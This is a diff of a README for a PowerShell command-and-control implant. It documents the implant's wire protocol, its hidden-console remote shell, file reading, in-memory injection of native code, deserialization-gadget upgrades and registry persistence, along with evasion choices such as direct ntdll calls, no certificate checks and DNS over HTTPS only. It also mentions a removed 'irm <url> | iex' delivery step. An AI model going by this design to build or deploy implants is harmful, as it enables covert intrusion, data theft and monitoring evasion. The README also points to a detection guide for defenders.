@@ -1,16 +1,40 @@
 # powershell-agent
 
-The PowerShell HTTP-beacon agent for the [C2](https://github.com/mrzaxaryan/C2) platform — a single
-static `.ps1` file ([`src/powershell-agent.ps1`](src/powershell-agent.ps1)) that turns its host
-process (Windows PowerShell) into an implant with no payload download and no bitness constraint of
-its own. It is the CLR-native twin of the JScript agent: same identity model, same wire contract,
-but native `byte[]` instead of the ADODB/cp1252 COM bridge.
+The standalone PowerShell agent for the [C2](https://github.com/mrzaxaryan/C2) platform: a single
+`.ps1` file, built from the layered source under [`src/`](src/), that turns its host process
+(Windows PowerShell) into a complete implant on its own. It is PIA — the Position-Independent
+Agent — transliterated into script: the same bootstrap, the same wire protocol, the same network
+posture, with none of PIA's binary. Nothing else is needed on the target: no C# stage, no PIC
+stage, no payload download.
 
-It targets **Windows PowerShell 2.0 through 5.1** (the in-box host on Win7–Win11): no classes,
-no `::new()`, no `Get-CimInstance`, TLS 1.2 via the numeric `SecurityProtocol` assignment that
-sidesteps the missing `Tls12` enum member on .NET 3.5. It does NOT run on PowerShell 7+ —
-`BinaryFormatter` is blocked/removed there, so the UpgradeNetFramework arm would fail (the beacon
-loop itself still works).
+It targets **Windows PowerShell 2.0 through 5.1** (the in-box host on Win7–Win11), in both
+bitnesses. Every construct is .NET 2.0-safe: no shift operators, no `::new()`, no
+`$PSScriptRoot`. PowerShell 7+ is not a target (the 0x0B arm needs `BinaryFormatter`, which
+.NET Core blocks; the rest of the agent is unverified there).
+
+## What runs where
+
+| Layer | How |
+|---|---|
+| Native calls | ntdll exports bound to delegate types **emitted at runtime** — no `DllImport`, no `Add-Type`, no compiler. ntdll's base comes from `Process.Modules`, its exports are found by name hash, and the PEB is reached through the C# agent's chain (a `gs:[0x30]` stub on an RWX page). |
+| Bootstrap | `AppBootstrapper`-free: the agent initializes itself — exports table, RWX scan, TEB, PEB — inside `Invoke-Agent`. |
+| TCP | `\Device\Afd\Endpoint` opened with `NtCreateFile`, driven by `NtDeviceIoControlFile`. No Winsock. |
+| TLS 1.3 | Written in script: `TLS_CHACHA20_POLY1305_SHA256`, secp256r1, the RFC 8446 key schedule. **The server certificate is not verified** (PIA's posture). |
+| Name resolution | DNS over HTTPS only, against public resolvers reached by IP literal (AAAA, then A). The operating system is never asked for a name. |
+| WebSocket | RFC 6455 client in script, `ws://` or `wss://`. |
+| Identity | The registry (`MachineGuid`), the SMBIOS system UUID, the PEB's environment and version fields — through ntdll. No WMI, no COM. |
+| File manager | `NtQueryDirectoryFile`, `NtReadFile`, a streamed SHA-256. Logical drives only. |
+| Shell | A `cmd.exe` on named pipes, started with `NtCreateUserProcess` over a console that has no window; only its two pipe ends are inherited. |
+| Crypto | ChaCha20-Poly1305, SHA-256, HMAC, HKDF and secp256r1 in script (SHA-256 and the CSPRNG from mscorlib). |
+| Exit | `RtlExitUserProcess(0)` — the process ends inside the agent. |
+
+The source is layered — `src/header.ps1`, then one file per layer under
+[`src/parts/`](src/parts/) — and [`build.ps1`](build.ps1) concatenates the fragments **inside**
+the one top-level symbol. [`tools/gen_crypto_hot.py`](tools/gen_crypto_hot.py) generates the two
+unrolled hot loops (`31-crypto-hot.ps1`): edit the generator, never the generated file.
+[`src/legacy-beacon-agent.ps1`](src/legacy-beacon-agent.ps1) is the HTTP-beacon agent this one
+replaces, kept as the reference for the 0x0B arm and its field notes; `build.ps1` does not
+build it.
 
 ## Environment contract
 
@@ -18,14 +42,21 @@ The agent carries **no baked configuration**. Its single input is the process en
 
 | Variable | Meaning |
 |---|---|
-| `H_URL` | The beacon endpoint — the HTTP relay root (`https://<relay>/`). Empty or unset ⇒ the agent logs once and returns `'fail'`. |
+| `W_URL` | The WebSocket listener — the panel's ws-tagged origin (`wss://<listener>/`, with the delivery's identity segment as the path when there is one). Empty or unset ⇒ the agent returns `'fail'`. |
 
 Everything else (identity, machine architecture, OS version) is derived on the target at runtime.
-`X-Client-Features` always ships `0800000000000000` (the `ExploitInsecureDeserialization`
-bit) — Windows PowerShell runs on the CLR, so `BinaryFormatter` deserialization works in-process
-natively (no `System.*` ActiveXObject gymnastics like the JScript host needs) and every build of
-this agent carries the UpgradeNetFramework arm. `X-Client-Id` is `3` (breed: PowerShell
-Agent).
+`X-Client-Features` always ships `1b00000000000000` — Shell, FileSystem,
+ExploitInsecureDeserialization and UpgradeNative; Display is not supported. `X-Client-Id` is `3`
+(breed: PowerShell Agent).
+
+**Names are resolved over DoH.** A listener whose name the public resolvers cannot answer is
+unreachable to this agent; an address literal in `W_URL` needs no resolution.
+
+**The listener's TLS must offer ChaCha20-Poly1305.** The agent offers the one suite, so a
+`wss://` listener needs its TLS terminated by a stack that has it: a CDN edge or reverse
+proxy in front of the panel, or the panel on Linux. Kestrel on Windows speaks SChannel, whose
+TLS 1.3 has no ChaCha suite — a `wss://` listener terminated directly on a Windows host
+refuses this agent's handshake. `ws://` to such a listener works.
 
 ## Host contract
 
@@ -33,97 +64,125 @@ Agent).
 window and process manipulation. The agent itself performs none. Concretely:
 
 - It defines exactly one top-level symbol: `function Invoke-Agent { ... }`. Everything else is
-  nested inside; nested functions write shared state through `$script:` prefixes (functions
-  can't assign the enclosing scope's plain vars).
-- It **returns** instead of exiting: `'exit'` (operator sent Exit) or `'fail'` (endpoint unset,
-  non-200 answer, or POST exception). The host decides what to do — typically quit the host
-  process on either value.
-- Logging is relay-ship only (`X-Log-Only: 1` frames) — no local echo, never fatal.
-- It reads `H_URL` from the process environment, so the host must set it (`$env:H_URL = ...`)
+  nested inside; nested functions write shared state through `$script:` prefixes.
+- The release build prints nothing. Its return value is the one word `'fail'` — the endpoint is
+  unset, the native layer could not come up, the first dial failed, or the one re-dial failed.
+  The host decides what to do with it.
+- The operator's Exit does not return: the agent acknowledges it, tears its shells down and
+  ends the process.
+- It reads `W_URL` from the process environment, so the host must set it (`$env:W_URL = ...`)
   **before** calling `Invoke-Agent`.
 
-The C2 PowerShell Loader panel is the reference host: it emits `$env:H_URL = '...'`, the
-agent text verbatim, then `$null = Invoke-Agent` — and serves the result through file
-hosting as `irm <url> | iex` (PowerShell 3+) or the `Net.WebClient` download-string
-one-liner (2.0-compatible).
+The C2 panel is the reference host — its Windows-Delivery PowerShell generator and its
+Persistence Manager both emit `$env:W_URL = '...'`, the agent text verbatim, then
+`$null = Invoke-Agent`. The generator's `.ps1` master rides a delivery container like any
+other launcher artifact; the Persistence Manager stages it in the registry and re-launches it
+at logon.
 
-## Beacon contract (v3)
+## Wire contract
 
-Spoken against the HTTP relay (see the `http-relay` worker — the beacon leg answers at its root):
+Spoken over one WebSocket connection (API 1):
 
-- **POST** to `H_URL` with the full identity header set (API 1) on every request; body =
-  RAW binary frames (`[u32le length][bytes]`), one frame per owed reply, empty body when none is
-  pending.
-- **Every successful answer is `200`**: body = frames of queued commands
-  (`[opcode][corrId u32le][payload]`), empty body = nothing queued. There is no 204; any non-200
-  is fatal.
-- The relay holds each request server-side for a random 20–30 s; the agent's `Timeout` is 45 s
-  (keep it > max-hold + 10 s if the relay window ever grows; `ReadWriteTimeout` is 15 s). On an
-  empty body the agent re-POSTs immediately.
-- **Failure is fatal**: a non-200 status or a POST exception returns `'fail'` — no retry loop.
-  Presence is re-established by re-delivery (e.g. on-logon persistence), not by the process
-  burning CPU against a dead relay.
+- **The upgrade carries the identity** — `X-Api-Version: 1`, `X-Device-Id` (the machine GUID in
+  its dashed lowercase form; omitted when the machine has none), `X-Session-Id` (a fresh GUID per
+  process, the same on every re-dial), `X-Device-Name`, `X-User-Id`, `X-Device-Arch`,
+  `X-App-Arch`, `X-Platform: Windows`, `X-OS-Version`, `X-OS-Build`, `X-Client-Commit` (when the
+  build stamped one), `X-Client-Id: 3`, `X-Client-Features: 1b00000000000000`. Every value is
+  HTTP-safe: a byte outside the printable ASCII range becomes `?`. There is no Hello frame.
+- **Commands** arrive as binary messages: `[opcode][corrId u32le][payload]`.
+- **Replies** go back as binary messages: `[status u32le][corrId u32le][body]`; id `0` =
+  unmatched.
+- Ping is answered with Pong; a Close frame is echoed and ends the session.
 
 ### Commands
 
 | Opcode | Command | Behavior |
 |---|---|---|
-| `0x0A` | Exit | Sets the exit flag; the loop unwinds and `Invoke-Agent` returns `'exit'`. |
-| `0x0B` | UpgradeNetFramework | Re-arms the process in place. Payload (latin-1 text after the opcode): `!d=`/`!e=` control lines, `NAME=value` env-var lines, a blank line, then `stage1b64\nblobB64`. The agent pins `COMPLUS_Version` itself first (v2.0.50727 on Win7 / build 7600-7601, else v4.0.30319 — the same OS rule the other agents use), applies the env lines, optionally deserializes the stage-1 blob, then deserializes the main gadget blob (plain drive, or script-driven delegate chain when `!d=1` + entry via `!e=`; the delegate's null argument is a one-element `object[]` — the marshaling of the JScript arm's `undefined`). Replies u32: `0` = chain completed, `1` = failed (log carries the message). |
-| other | unknown | Replies u32 `2`. |
+| `0x01` | OpenShell | Starts a hidden-console `cmd.exe`; the agent assigns the id (its slot, 0–255). Reply `[status][shellId u64]`. |
+| `0x02` | WriteShell | `[shellId u64][UTF-8 input]`. The text is transcoded to the console's OEM code page. Status 1 for an id that was never opened or has died. |
+| `0x03` | ReadShell | Everything `cmd.exe` wrote since the last read, UTF-8. An idle shell reads as an empty success; a dead one as status 1 (the panel opens a fresh shell). |
+| `0x04` | CloseShell | Terminates the shell and frees its slot. |
+| `0x05` | ListDirectory | `[path UTF-16LE, NUL]`; an empty path lists the roots. Reply `[status][count u32][format u32 = 3][entries]` — the compact listing the panel parses. A failure answers `[status 1][cause u32]` with PIA's platform-independent codes (67 access denied · 68 path not found · 69 device gone · 59 path too long). |
+| `0x06` | ReadFile | `[count u64][offset u64][path]`. Reply `[status][bytesRead u64][data]`; at most 16 MiB a command. |
+| `0x07` | HashFile | `[count u64][offset u64][path]`. Reply `[status][SHA-256 32 bytes]` of `count` bytes from `offset` — the whole file when count is 0. |
+| `0x08` `0x09` | GetDisplays / GetScreenshot | Not supported: status 2. |
+| `0x0A` | Exit | Acknowledged with status 0, then the process ends. |
+| `0x0B` | UpgradeNetFramework | Re-arms the process in place with the C# HTTP-beacon agent. Payload (latin-1 text after the opcode): `!d=`/`!e=` control lines, `NAME=value` env-var lines, a blank line, then `stage1b64\nblobB64`. The agent pins `COMPLUS_Version` itself first (v2.0.50727 on Win7, else v4.0.30319 — the same OS rule the other agents use), applies the env lines, optionally deserializes the stage-1 blob, then deserializes the main gadget blob (plain drive, or script-driven delegate chain when `!d=1` + entry via `!e=`; the delegate's null argument is a one-element `object[]` — the marshaling of the JScript arm's `undefined`). Replies `0` = chain returned, `1` = failed. When the successor takes the thread for good, nothing after the chain runs and no reply is sent. |
+| `0x0C` | UpgradeNative | Re-arms the process in place with the PIC WebSocket agent. Payload: `[binLen u32le][PIC][NAME=value lines]` — the bytes ride the command. The agent sets the variables (`W_URL` among them), copies the image into RWX memory, writes the injector's parameter block to the TEB, **replies status 0 first**, then hands the thread to the image's entry (`int entry(ulong injectorVersion)`). While the injected agent lives the call never returns; if it returns, this process goes on being the PowerShell agent. `1` = nothing was staged (no or short payload, an unusable image size, a variable that could not be set). |
+| other | unknown | Replies `2`. |
 
-Every reply echoes the command's correlation id after its status: `[status:u32le][corrId:u32le]`;
-id 0 = unmatched.
+## Lifecycle
 
-## Debug vs release
+- The first dial that fails ends the agent (`'fail'`).
+- A session that drops is **re-dialed once, immediately**: the same session id, the same device
+  id, the shells gone. When that dial fails too, the agent ends (`'fail'`).
+- One thread runs everything, PIA-style: a command is handled to completion before the next
+  message is read.
+
+## Build, flavors, debug
 
 PowerShell has no preprocessor, so the flavor split is a **line tag**: any source line ending in a
-`#dbg` comment exists only in the debug build. [`build.ps1`](build.ps1) splits the flavors and
-gates the result (both flavors must parse and keep the fetch-contract needle; the release flavor
-must carry zero debug surface — the build fails loudly otherwise):
+`#dbg` comment exists only in the debug build. [`build.ps1`](build.ps1) assembles the fragments,
+splits the flavors and gates the result (both flavors must parse, carry the fetch-contract
+needle exactly once and keep `W_URL`; the release flavor must carry zero debug surface and none
+of the surfaces this agent exists to drop — the build fails loudly otherwise):
 
 ```
-powershell -NoProfile -ExecutionPolicy Bypass -File build.ps1
+powershell -NoProfile -ExecutionPolicy Bypass -File build.ps1 [-Commit <revision>]
 # → dist/powershell-agent.ps1        release: every #dbg line REMOVED (zero diagnostics)
 # → dist-debug/powershell-agent.ps1  debug:   #dbg lines kept, tag suffix dropped
 ```
 
-The debug build pops a **blocking topmost MessageBox per milestone** (the csharp-agent
+The debug build has two voices. A **topmost MessageBox per milestone** (the csharp-agent
 `Diag.Show` contract — WScript.Shell `Popup`, caption `ps-agent dbg <step>`): `[1] start`
-(pid + PS/CLR versions), `[2] H_URL`, `[3] tls`, `[5] identity`, `[6]`/`[7] POST #1` (first
-beacon cycle only — healthy idle iterations stay silent), then the command-path stages —
-`[ans] bytes` / `[ans] head` (a NON-empty answer only: length + first 8 bytes in hex),
-`[frames] n` (parsed frame count), `[cmd] 0x…` per dispatched command, `[0x0A] flag set` /
-`[0x0A] unwinding` (the Exit unwind), `[loop] threw` (the dispatch loop's debug-only
-try/catch — pops instead of the process dying silently), then the answer-read probes —
-`[resp] cl` (a NON-empty response ContentLength only: the relay answered with bytes),
-`[read] threw` (the answer-read catch), and the TLS trio `[3c] expect100` / `[3a] proto` /
-`[3b] bump to` (pinpoints which ServicePointManager line throws on CLR2), `[exit] …` on
-fatal branches, `[0x0B] upgrade failed` with the exception message. Hand-debugging only:
-popups are operator-visible and every call costs a click.
+(pid + PS version), `[3] identity`, `[5] session dropped`, `[0x0C] injected`, `[exit] …` on the
+fatal branches. And the same lines on **stdout**, plus one per command (`[cmd] 0x… corrId … ->
+status …`, never for a ReadShell poll) — PIA's `Console.Write`, straight through `NtWriteFile`.
+Hand-debugging only: popups are operator-visible and every one costs a click.
 
 CI publishes two rolling pre-releases from `main` with the same asset filename — **the tag is
 the flavor** (the csharp-agent contract): `release` = release flavor, `debug` = debug flavor.
-The CI smoke test runs the release flavor only (a debug popup would park an unattended runner
-forever). Never deliver the `debug` flavor to an operational target.
+Never deliver the `debug` flavor to an operational target.
 
-## Local verification
+## Verification
+
+Everything below runs on real Windows PowerShell 5.1, 64- and 32-bit (`tests/`):
 
 ```
-powershell -NoProfile -Command ". .\src\powershell-agent.ps1; Invoke-Agent"
+powershell -NoProfile -ExecutionPolicy Bypass -File tests/test-kernel.ps1      # the ntdll bootstrap, against Process.Modules / NtQueryInformationProcess
+powershell -NoProfile -ExecutionPolicy Bypass -File tests/test-crypto.ps1      # RFC 8439 / 4231 / 5869 / 8446-§3 and secp256r1 vectors
+powershell -NoProfile -ExecutionPolicy Bypass -File tests/test-identity.ps1    # the identity, against the registry, WMI and the environment
+powershell -NoProfile -ExecutionPolicy Bypass -File tests/test-fs.ps1          # list / read / hash, against the OS and the panel's own parser
+powershell -NoProfile -ExecutionPolicy Bypass -File tests/test-shell.ps1       # the hidden-console shell, its windows, its teardown
+powershell -NoProfile -ExecutionPolicy Bypass -File tests/test-net.ps1         # sockets, DoH, TLS 1.3, WebSocket (-NoNetwork keeps it offline)
+powershell -NoProfile -ExecutionPolicy Bypass -File tests/test-agent.ps1       # the BUILT agent end to end, against tests/hubpeer.py
 ```
 
-Expected: with `H_URL` unset, a clean `'fail'` return; against a live relay (`wrangler dev` in
-the `http-relay` repo), the beacon appears with its parsed identity and answers
-queued commands. A loopback harness (POST capture + scripted framed answers) is how the reply
-framing and Exit paths were verified during development.
+`hubpeer.py` is a loopback stand-in for the panel's agent hub (stdlib Python): it checks the
+upgrade and the identity headers, drives the command battery, closes the socket twice (one
+re-dial, then `'fail'`), sends Exit, and refuses an upgrade. With `W_URL` unset the release
+agent prints exactly `result: fail`:
+
+```
+powershell -NoProfile -Command "& { `$env:W_URL = `$null; . .\dist\powershell-agent.ps1; Invoke-Agent }"
+```
+
+## Cost of doing it in script
+
+Measured on one development box (Windows 11, PowerShell 5.1 x64); the 32-bit host measures the
+same. A TLS 1.3 handshake costs about **9 s** (two P-256 scalar multiplications) and a DoH lookup
+about **9 s** (one handshake). The first connection to a named `wss://` listener therefore takes
+about **18 s** where the AAAA answer is usable and about **30 s** where it is not — the failed
+IPv6 attempt costs a second lookup before the A one; every later connection (the address is
+remembered) about 9. Record traffic runs near
+**200 KB/s** in each direction. The agent itself comes up in about 1.5 s; a directory listing
+takes tens of milliseconds and a 5 MiB SHA-256 about 30 ms. A loopback `ws://` listener skips
+both handshakes.
 
 ## For defenders
 
 [DEFENSE.md](DEFENSE.md) is the detection guide for this agent: network and host indicators
-derived from the source (with line references), detection opportunities, and a MITRE ATT&CK
-mapping. Detection engineering against PowerShell implants benefits from the platform's own
-logging surface (`ScriptBlock Logging`, module logging, AMSI) — details there.
+derived from the source, detection opportunities, and a MITRE ATT&CK mapping.
 
 ## License
 
